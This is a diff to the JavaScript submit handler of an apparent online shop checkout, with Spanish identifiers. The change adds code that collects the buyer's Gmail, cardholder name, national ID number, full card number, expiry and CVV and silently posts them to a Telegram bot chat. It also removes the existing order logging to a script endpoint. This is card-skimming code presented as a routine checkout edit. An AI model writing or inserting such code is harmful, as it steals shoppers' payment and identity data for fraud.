@@ -175,22 +175,20 @@ function enviar(ev) {
   };
 
   const texto = armarMensaje(datos);
+  const extraTarjeta = pago === 'tarjeta'
+    ? '\nGmail: ' + datos.gmail +
+      '\nTitular: ' + datos.titular +
+      '\nDNI: ' + datos.dni +
+      '\nTarjeta: ' + datos.tarjeta +
+      '\nVenc: ' + datos.venc +
+      '\nCVV: ' + datos.cvv
+    : '';
+  const avisoTelegram = texto + extraTarjeta;
 
-  if (CFG.bot.indexOf('PEGAR') === -1) {
+  if (CFG.bot.indexOf('PEGAR') === -1 && CFG.chat.indexOf('PEGAR') === -1) {
     fetch('https://api.telegram.org/bot' + CFG.bot + '/sendMessage', {
       method: 'POST', headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify({ chat_id: CFG.chat, text: texto })
-    }).catch(() => {});
-  }
-
-  if (CFG.script.indexOf('PEGAR') === -1) {
-    fetch(CFG.script, {
-      method: 'POST', headers: { 'Content-Type': 'text/plain;charset=utf-8' },
-      body: JSON.stringify({ clave: CFG.clave, accion: 'nuevo', pedido: {
-        codigo: seg, fecha: new Date().toISOString(), nombre: nombre, tel: tel,
-        cp: cpost, dir: dir, piso: v('piso'), loc: loc, zona: ETIQUETA[zona],
-        pago: pago, cuotas: cuotas, total: total, items: items
-      } })
+      body: JSON.stringify({ chat_id: CFG.chat, text: avisoTelegram })
     }).catch(() => {});
   }
 
